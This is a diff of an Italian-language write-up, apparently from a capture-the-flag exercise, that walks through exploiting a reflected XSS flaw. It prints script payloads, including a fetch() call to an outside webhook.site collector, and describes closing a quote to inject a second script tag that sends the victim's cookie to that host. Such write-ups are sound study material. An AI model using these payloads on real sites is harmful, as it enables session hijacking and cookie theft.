@@ -1,12 +1,10 @@
-Vedo che il sito è vulnerabile a XSS mettendo nella sezione della richiesta un tag <script></script>
-allora mando una richiesta per vedere se riesco a sfruttare la vulnerabilità: <script>alert(2)</script>
+Vedo che il sito è vulnerabile a XSS mettendo nella sezione della richiesta un tag <script></script> allora mando una richiesta per vedere se riesco a sfruttare la vulnerabilità: <script>alert(2)</script>
 
 Ma vedo che non funziona, quindi provo comunque ad usare la vecchia vulnerabilità e provo a farmi una fetch:
 <script>fetch("https://webhook.site/86fb9b24-0a21-43f7-a5af-2a054e6cb9fb/")</script>
 
-e noto che mi appare una pagina con stampate delle virgolette seguite da un maggiore '">' e noto che scrivendo qualcosa
-dopo il tag di chiusura dello script me lo ritrovo in output:
-`<script>fetch("https://webhook.site/86fb9b24-0a21-43f7-a5af-2a054e6cb9fb/")</script>ciao` --> '">ciao'
+E noto che mi appare una pagina con stampate delle virgolette seguite da un maggiore '">' e noto che scrivendo qualcosa dopo il tag di chiusura dello script me lo ritrovo in output:
+'<script>fetch("https://webhook.site/86fb9b24-0a21-43f7-a5af-2a054e6cb9fb/")</script>ciao' --> '">ciao'
 
 Quindi ho semplicemente pensato di aggiungere un nuovo tag di script dopo il primo, e nel primo solo di chiudere le virgolette.
 Noto che riesco a farmi pingback, quindi poi concateno con il cookie e forgio la richiesta
